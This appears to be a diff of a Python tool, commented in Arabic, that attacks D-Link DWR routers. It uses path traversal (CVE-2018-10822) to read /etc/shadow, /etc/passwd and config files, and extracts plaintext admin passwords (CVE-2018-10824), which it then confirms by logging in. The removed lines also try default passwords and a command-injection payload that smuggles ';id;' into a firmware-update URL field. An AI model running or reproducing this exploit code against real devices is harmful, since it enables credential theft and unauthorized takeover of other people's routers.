@@ -299,14 +299,17 @@ def _analyze_leaked(res, fpath, txt, host, port, timeout):
         return
 
 def _scan_target(host, port, timeout=8):
-    res = {"target": f"{host}:{port}" if port else host,
-           "model":"", "firmware":"", "serial":"",
-           "username":"", "password":"", "hash":"", "hash_type":"",
-           "source":"", "vulnerable":False, "reason":"", "leaks":{}}
+    res = {
+        "target": f"{host}:{port}" if port else host,
+        "model": "", "firmware": "", "firmware_major": 0,
+        "manufacturer": "", "serial": "",
+        "username": "", "password": "", "hash": "", "hash_type": "",
+        "source": "", "vulnerable": False, "reason": "", "leaks": {}
+    }
     s = _dl_session(host, port, timeout)
     base = s.base
 
-    # Fingerprint
+    # 1) بصمة أولية (بدون مصادقة — قد تعمل)
     try:
         r = s.get(f"{base}/devinfo?area=notice|net|version", timeout=timeout)
         if r.status_code == 200 and r.text:
@@ -315,93 +318,95 @@ def _scan_target(host, port, timeout=8):
                                ("SerialNumber","serial")]:
                 m = re.search(rf'"{key}"\s*:\s*"([^"]+)"', r.text)
                 if m: res[field] = m.group(1)
-            if not res["model"]:
-                m = re.search(r'(DWR-[A-Za-z0-9-]+|DIR-[A-Za-z0-9-]+)', r.text)
-                if m: res["model"] = m.group(1)
     except Exception: pass
 
-    # Path traversal — try many files, DO NOT break on first success
-    traversal_paths = ["/tmp/XXX/0","/tmp/csman/0","/tmp/config/0","/var/config/0",
-                       "/etc/passwd","/etc/shadow","/etc/version","/etc/board.json",
-                       "/tmp/var/config/csman/0","/etc/csman/0","/tmp/sysinfo/model","/proc/version"]
-    prefixes = ["/uir//","/uir/..//","/uir/../"]
-    traversal_ok = False; files_read = 0
-    for fpath in traversal_paths:
-        for prefix in prefixes:
-            try:
-                r = s.get(f"{base}{prefix}{fpath.lstrip('/')}", timeout=timeout)
-                if r.status_code != 200 or not r.content or len(r.content) < 10: continue
-                raw = r.content
-                # رفض HTML
-                head = raw[:500].decode("latin-1", "ignore").lower()
-                if re.search(r'<html|<head|<body|<!doctype|<script', head): continue
-                traversal_ok = True; files_read += 1
-                # تخزين أول 250 حرفاً من النص المستخرج
-                strings_preview = _strings_from_binary(raw)[:5]
-                res["leaks"][fpath] = " | ".join(strings_preview)[:250]
-
-                # ✅ معالجة الملفات الثنائية (config) أولاً — كلمة المرور نص صريح
-                if "/tmp/" in fpath or "config" in fpath:
-                    bin_creds = _extract_plaintext_password_from_binary(raw)
-                    if bin_creds.get("password"):
-                        user = res["username"] or "admin"
-                        pwd = bin_creds["password"]
-                        verified = _verify_dl_login(host, port, timeout, user, pwd)
-                        res["username"] = user; res["password"] = pwd
-                        res["source"] = f"CVE-2018-10824 ({fpath} -> {bin_creds.get('field','binary')})" + (" [verified]" if verified else " [UNVERIFIED]")
-                        if verified: res["vulnerable"] = True
-                        else: res["reason"] = "Plaintext password extracted from binary but login failed"
-                        break
-
-                # معالجة الملفات النصية العادية (passwd/shadow/version)
-                txt = raw.decode("latin-1", "ignore")
-                _analyze_leaked(res, fpath, txt, host, port, timeout)
-                break
-            except Exception: continue
-
-    if traversal_ok:
-        if not res["source"]: res["source"] = f"CVE-2018-10822 (traversal: {files_read} files read)"
-        res["vulnerable"] = True
-
-    # Default creds
-    if not res["password"] and not res["hash"]:
-        for pwd in ("","admin","Admin","password","dlink","123456"):
-            try:
-                s2 = _dl_session(host, port, timeout)
-                r = s2.post(f"{s2.base}/login.cgi", data={"username":"admin","password":pwd},
-                            timeout=timeout, allow_redirects=True)
-                if r.status_code in (200, 302) and _verify_dl_login(s2, s2.base, timeout):
-                    res["username"]="admin"; res["password"]=pwd
-                    res["source"] = (res["source"]+" + default creds") if res["source"] else "default creds (verified)"
-                    res["vulnerable"]=True; break
-            except Exception: continue
-
-    # EXCU_SHELL
-    if not res["vulnerable"]:
+    # 2) Traversal: اقرأ csman/0 — الملف الأساسي للإعدادات
+    raw = None
+    for path in ["/tmp/csman/0","/tmp/XXX/0","/tmp/var/config/0","/tmp/config/0","/var/config/0"]:
         try:
-            r = s.get(f"{base}/EXCU_SHELL", timeout=timeout)
-            if r.status_code == 200 and "uid=" in r.text:
-                res["vulnerable"]=True; res["source"]="CVE-2018-19300 (EXCU_SHELL)"
-        except Exception: pass
+            r = s.get(f"{base}/uir//{path.lstrip('/')}", timeout=timeout)
+            if r.status_code == 200 and r.content and len(r.content) > 20:
+                if not re.search(rb'<html|<body|<head|<!doctype', r.content[:200], re.I):
+                    raw = r.content
+                    res["leaks"][path] = " | ".join(_strings_from_binary(raw)[:10])[:200]
+                    break
+        except Exception: continue
 
-    # DWR-M921
-    if not res["vulnerable"] and ("M921" in res.get("model","") or not res["model"]):
+    if not raw:
+        res["reason"] = "Traversal failed — /tmp/csman/0 not readable"
+        return res
+
+    strings = _strings_from_binary(raw)
+    joined = "\n".join(strings)
+
+    # 3) استخرج firmware (نمط V%d.%d)
+    m = re.search(r'\bV(\d+)\.(\d+)(b(\d+))?', joined)
+    if m:
+        v = f"V{m.group(1)}.{m.group(2)}"
+        if m.group(4): v += f"b{m.group(4)}"
+        res["firmware"] = v
+        res["firmware_major"] = int(m.group(1))
+
+    # model + manufacturer
+    m = re.search(r'(DWR-\d+[A-Z0-9]*)', joined)
+    if m: res["model"] = m.group(1)
+    if "AMIT" in joined: res["manufacturer"] = "AMIT"
+    elif "D-Link Systems" in joined: res["manufacturer"] = "D-Link"
+
+    # 4) القرار الحاسم بناءً على الإصدار
+    major = res.get("firmware_major", 0)
+    if major == 0:
+        res["reason"] = "Cannot determine firmware version from csman/0"
+        return res
+
+    if major >= 3:
+        res["vulnerable"] = False
+        res["reason"] = f"Firmware {res['firmware']} >= V3.00 — PATCHED against CVE-2018-10822/23/24. Device is NOT vulnerable."
+        return res
+
+    # 5) firmware <= 2.x → مصاب محتمل
+    extra = ["/etc/shadow","/etc/config/luci","/etc/config/dlink","/tmp/XXX/0","/etc/passwd"]
+    all_strings = list(strings)
+    for path in extra:
         try:
-            r = s.post(f"{base}/boafrm/formLtefotaUpgradeQuectel",
-                       data={"fota_url":"http://127.0.0.1;id;"}, timeout=timeout)
-            if r.status_code == 200 and "uid=" in r.text:
-                res["vulnerable"]=True; res["source"]="CVE-2026-2168"
-        except Exception: pass
+            r = s.get(f"{base}/uir//{path.lstrip('/')}", timeout=timeout)
+            if r.status_code == 200 and r.content:
+                if not re.search(rb'<html|<!doctype', r.content[:200], re.I):
+                    res["leaks"][path] = " | ".join(_strings_from_binary(r.content)[:5])[:200]
+                    all_strings.extend(_strings_from_binary(r.content))
+        except Exception: continue
 
-    # Reason
-    if not res["vulnerable"]:
-        res["reason"] = "No known vulnerability matched"
-    elif res["password"]:
-        res["reason"] = "Password found" + (" (cracked)" if res["hash"] else " (plaintext)")
-    elif res["hash"]:
-        res["reason"] = f"Hash only ({res['hash_type']}) — not in common list. Use hashcat/john offline: hash={res['hash'][:40]}..."
-    elif res["vulnerable"] and not (res["password"] or res["hash"]):
-        res["reason"] = f"Traversal works ({files_read} files) but no creds extracted — files: {list(res['leaks'].keys())}"
+    full = "\n".join(all_strings)
+
+    # 6) ابحث عن AdminPassword فقط (تجاهل Linux hash تماماً)
+    candidates = []
+    for m in re.finditer(r'(?:AdminPassword|AdminPass|sysAdminPassword|HTTPPassword)\s*[=:]\s*["\']?([^\s"\';<>]{2,})', full, re.I):
+        v = m.group(1).strip().strip('"\'')
+        if _is_valid_password(v) and not _looks_like_firmware_or_version(v):
+            candidates.append(v)
+    candidates = list(dict.fromkeys(candidates))
+
+    # 7) تحقق فعلي عبر login
+    for pwd in candidates:
+        if _verify_dl_login(host, port, timeout, "admin", pwd):
+            res["username"] = "admin"
+            res["password"] = pwd
+            res["vulnerable"] = True
+            res["source"] = "CVE-2018-10824 (csman/0, VERIFIED via login)"
+            res["reason"] = "Password extracted AND verified"
+            return res
+
+    # 8) الثغرة تعمل لكن لا كلمة مرور
+    res["vulnerable"] = True
+    res["source"] = "CVE-2018-10822 (traversal works)"
+    if candidates:
+        res["reason"] = f"Firmware {res['firmware']} <= 2.02, traversal works. Found {len(candidates)} password candidate(s), but none verified via login."
+    else:
+        res["reason"] = f"Firmware {res['firmware']} <= 2.02, traversal works. No AdminPassword in accessible config files."
+
+    # 9) احذف Linux root hash — ليس كلمة مرور الموقع
+    res["hash"] = ""
+    res["hash_type"] = ""
     return res
 
 
